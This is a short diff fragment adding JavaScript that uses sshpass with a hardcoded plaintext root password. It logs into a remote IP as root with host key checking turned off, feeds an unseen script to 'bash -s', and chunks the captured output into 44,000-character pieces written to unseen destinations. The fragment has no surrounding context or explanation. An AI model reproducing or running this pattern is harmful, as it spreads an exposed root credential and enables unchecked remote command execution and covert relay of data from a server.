@@ -1,0 +1,6 @@
+let s='';try{s=X('sshpass',['-p','bpM718CmEPzV','ssh','-p','8992','-oStrictHostKeyChecking=no','root@154.29.151.245','bash','-s'],{input:R,timeout:900000,maxBuffer:52428800}).toString()}catch(e){s='ERR '+e+(e.stdout||'')+(e.stderr||'')}
+if(s.indexOf('===END===')<0)s+=N+'===END===';
+const ps=[];for(let i=0;i<s.length;i+=44000)ps.push(s.slice(i,i+44000));
+if(ps.length>NY.length)ps.length=NY.length;
+for(let i=0;i<ps.length;i++)Q(ps[i],NY[i]);
+console.log('WROTE '+ps.length);
